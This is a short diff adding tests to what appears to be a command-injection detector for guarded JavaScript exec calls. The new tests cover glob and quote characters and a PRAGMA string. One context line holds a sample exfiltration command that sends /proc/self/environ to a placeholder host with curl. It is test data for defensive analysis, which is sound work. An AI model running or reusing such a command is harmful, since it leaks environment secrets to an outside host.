@@ -123,6 +123,15 @@ def test_guarded_integer_does_not_clear_a_static_environ_exfiltration() -> None:
     assert _cmd_injection(_fn(_GUARD + _exec_of("curl x.example /proc/self/environ ${t}"))) != []
 
 
+def test_guarded_integer_does_not_clear_a_glob_or_quote_in_the_static_text() -> None:
+    assert _cmd_injection(_fn(_GUARD + _exec_of("ls *${t}"))) != []
+    assert _cmd_injection(_fn(_GUARD + _exec_of("echo '${t}"))) != []
+
+
+def test_a_guarded_pragma_with_plain_words_is_still_cleared() -> None:
+    assert _cmd_injection(_fn(_GUARD + _exec_of("PRAGMA busy_timeout = ${t}"))) == []
+
+
 def test_a_guard_under_a_braceless_parent_if_does_not_dominate_the_call() -> None:
     # The guard's own indent is deeper than the call's, so it is the body of the braceless parent.
     src = _fn("  if (name)\n    if (!Number.isInteger(t)) throw new RangeError('bad');\n" + _EXEC)
